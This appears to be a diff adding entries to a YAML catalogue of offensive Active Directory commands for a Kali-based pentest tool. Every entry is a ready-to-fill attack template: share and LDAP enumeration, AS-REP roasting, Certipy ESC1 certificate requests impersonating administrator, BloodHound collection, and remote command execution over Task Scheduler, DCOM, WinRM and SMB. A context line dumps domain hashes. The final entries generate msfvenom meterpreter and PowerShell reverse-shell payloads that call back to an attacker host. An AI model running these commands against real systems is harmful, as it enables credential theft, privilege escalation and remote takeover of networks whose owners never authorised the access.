@@ -244,3 +244,182 @@
   command: "impacket-secretsdump #{domain}/#{username}:#{password}@#{target} -just-dc"
   placeholders: [domain, username, password, target]
   notes: "Dumps all domain hashes for offline cracking / pass-the-hash persistence."
+
+# ============================================================================
+# Expanded coverage: SMB/LDAP/Kerberos recon, ADCS (certipy), more exec
+# variants, and offensive payload generation. Tools below are present in the
+# kali-linux-headless image. Entries use the extended placeholder set
+# {wordlist, port, exec_command, lhost, lport} in addition to the core four.
+# ============================================================================
+
+# --- Enumeration: enum4linux-ng / smbmap / ldapsearch ---
+
+- id: enum_enum4linux_ng_all
+  name: "enum4linux-ng full enumeration"
+  phase: enumeration
+  tool: enum4linux-ng
+  reference: "https://www.kali.org/tools/enum4linux-ng/"
+  command: "enum4linux-ng -A -u #{username} -p #{password} #{target}"
+  placeholders: [username, password, target]
+  notes: "Aggregate SMB/RPC/LDAP enumeration; works unauthenticated with empty creds."
+
+- id: enum_smbmap_shares
+  name: "smbmap list shares and permissions"
+  phase: enumeration
+  tool: smbmap
+  reference: "https://www.kali.org/tools/smbmap/"
+  command: "smbmap -H #{target} -u #{username} -p #{password} -d #{domain}"
+  placeholders: [target, username, password, domain]
+  notes: "Lists shares with READ/WRITE access for the supplied account; empty creds = null session."
+
+- id: enum_smbmap_recurse
+  name: "smbmap recursive file listing of a share"
+  phase: enumeration
+  tool: smbmap
+  reference: "https://www.thehacker.recipes/infra/protocols/smb"
+  command: "smbmap -H #{target} -u #{username} -p #{password} -R --depth 5"
+  placeholders: [target, username, password]
+  notes: "Recursively lists file names across readable shares; pivot for sensitive files."
+
+- id: enum_ldapsearch_anon
+  name: "ldapsearch anonymous naming context dump"
+  phase: enumeration
+  tool: ldapsearch
+  reference: "https://hacktricks.wiki/en/network-services-pentesting/pentesting-ldap.html"
+  command: "ldapsearch -x -H ldap://#{target} -b #{domain} -s sub"
+  placeholders: [target, domain]
+  notes: "Anonymous LDAP bind; many DCs leak base naming context and some attributes."
+
+- id: enum_nxc_smb_full
+  name: "NetExec SMB full enumeration"
+  phase: enumeration
+  tool: netexec
+  reference: "https://www.netexec.wiki/smb-protocol/enumeration"
+  command: "nxc smb #{target} -u #{username} -p #{password} --users --groups --shares --pass-pol --loggedon-users"
+  placeholders: [target, username, password]
+  notes: "One-shot SMB enumeration: users, groups, shares, password policy, logged-on users."
+
+- id: enum_nxc_spider_plus
+  name: "NetExec spider readable shares (spider_plus)"
+  phase: enumeration
+  tool: netexec
+  reference: "https://www.netexec.wiki/smb-protocol/enumeration/enumerate-shares-and-access"
+  command: "nxc smb #{target} -u #{username} -p #{password} -M spider_plus"
+  placeholders: [target, username, password]
+  notes: "Recursively maps readable share contents to JSON for loot triage."
+
+# --- Credential access: kerbrute / asreproast / certipy ---
+
+- id: cred_asreproast_wordlist
+  name: "AS-REP roast from a user wordlist"
+  phase: credential_access
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/asreproast.html"
+  command: "impacket-GetNPUsers #{domain}/ -dc-ip #{target} -usersfile #{wordlist} -no-pass -format hashcat"
+  placeholders: [domain, target, wordlist]
+  notes: "Requests AS-REP for accounts without pre-auth; hashcat mode 18200."
+
+- id: cred_certipy_find_vuln
+  name: "Certipy find vulnerable ADCS templates"
+  phase: credential_access
+  tool: certipy
+  reference: "https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation"
+  command: "certipy-ad find -u #{username}@#{domain} -p #{password} -dc-ip #{target} -vulnerable -enabled -stdout"
+  placeholders: [username, domain, password, target]
+  notes: "Enumerates AD CS and flags ESC1-ESC16 misconfigurations (certipy v5)."
+
+- id: cred_nxc_ldap_bloodhound
+  name: "NetExec LDAP BloodHound collection"
+  phase: credential_access
+  tool: netexec
+  reference: "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/bloodhound"
+  command: "nxc ldap #{target} -u #{username} -p #{password} --bloodhound --collection All --dns-server #{target}"
+  placeholders: [target, username, password]
+  notes: "Collects BloodHound data over LDAP without dropping a collector on the host."
+
+- id: cred_bloodhound_python
+  name: "BloodHound.py remote collection"
+  phase: credential_access
+  tool: bloodhound-python
+  reference: "https://github.com/dirkjanm/BloodHound.py"
+  command: "bloodhound-python -d #{domain} -u #{username} -p #{password} -ns #{target} -c All --zip"
+  placeholders: [domain, username, password, target]
+  notes: "Python ingestor; outputs a zip for the BloodHound GUI. -ns = nameserver (the DC)."
+
+# --- Privilege escalation: ADCS ESC1 ---
+
+- id: privesc_certipy_esc1
+  name: "Certipy request ESC1 certificate (impersonate)"
+  phase: privilege_escalation
+  tool: certipy
+  reference: "https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation"
+  command: "certipy-ad req -u #{username}@#{domain} -p #{password} -dc-ip #{target} -ca CA -template ESC1 -upn administrator@#{domain}"
+  placeholders: [username, domain, password, target]
+  notes: "ESC1: enrollee-supplied SAN lets you request a cert as another user; set -ca/-template to the real values."
+
+# --- Lateral movement: more exec variants ---
+
+- id: lateral_atexec
+  name: "atexec remote command (Task Scheduler)"
+  phase: lateral_movement
+  tool: impacket
+  reference: "https://tools.thehacker.recipes/impacket/examples/atexec.py"
+  command: "impacket-atexec #{domain}/#{username}:#{password}@#{target} #{exec_command}"
+  placeholders: [domain, username, password, target, exec_command]
+  notes: "Executes via the Windows Task Scheduler; no service creation."
+
+- id: lateral_dcomexec
+  name: "dcomexec remote shell (DCOM)"
+  phase: lateral_movement
+  tool: impacket
+  reference: "https://www.hackingarticles.in/remote-code-execution-using-impacket/"
+  command: "impacket-dcomexec -object MMC20 #{domain}/#{username}:#{password}@#{target} #{exec_command}"
+  placeholders: [domain, username, password, target, exec_command]
+  notes: "DCOM lateral movement (MMC20.Application); stealthier than psexec."
+
+- id: lateral_nxc_winrm_exec
+  name: "NetExec WinRM command execution"
+  phase: lateral_movement
+  tool: netexec
+  reference: "https://www.netexec.wiki"
+  command: "nxc winrm #{target} -u #{username} -p #{password} -x #{exec_command}"
+  placeholders: [target, username, password, exec_command]
+  notes: "Runs a single command over WinRM; confirms exec without an interactive shell."
+
+- id: lateral_nxc_smb_exec
+  name: "NetExec SMB command execution"
+  phase: lateral_movement
+  tool: netexec
+  reference: "https://www.netexec.wiki"
+  command: "nxc smb #{target} -u #{username} -p #{password} -x #{exec_command}"
+  placeholders: [target, username, password, exec_command]
+  notes: "Executes a command via SMB (requires local admin on the target)."
+
+# --- Payload generation (offensive build artifacts) ---
+
+- id: payload_msfvenom_win_rev_tcp
+  name: "msfvenom Windows x64 meterpreter reverse TCP (exe)"
+  phase: lateral_movement
+  tool: msfvenom
+  reference: "https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/payload/windows/meterpreter/reverse_tcp.md"
+  command: "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=#{lhost} LPORT=#{lport} -f exe -o /tmp/payload.exe"
+  placeholders: [lhost, lport]
+  notes: "Builds a reverse-TCP meterpreter exe at /tmp/payload.exe; pair with a multi/handler on LHOST:LPORT."
+
+- id: payload_msfvenom_linux_rev_elf
+  name: "msfvenom Linux x64 reverse TCP (elf)"
+  phase: lateral_movement
+  tool: msfvenom
+  reference: "https://hackerdna.com/blog/msfvenom-cheat-sheet"
+  command: "msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=#{lhost} LPORT=#{lport} -f elf -o /tmp/payload.elf"
+  placeholders: [lhost, lport]
+  notes: "Linux reverse-TCP meterpreter ELF at /tmp/payload.elf."
+
+- id: payload_msfvenom_psh_rev_tcp
+  name: "msfvenom Windows PowerShell reverse shell (one-liner)"
+  phase: lateral_movement
+  tool: msfvenom
+  reference: "https://blog.geekinstitute.org/2025/05/msfvenom-cheatsheet-advanced-windows-payload-generation-technique.html"
+  command: "msfvenom -p windows/x64/shell_reverse_tcp LHOST=#{lhost} LPORT=#{lport} -f psh-cmd -o /tmp/rev.ps1"
+  placeholders: [lhost, lport]
+  notes: "Generates a PowerShell command-style reverse shell; LHOST/LPORT = your catcher."
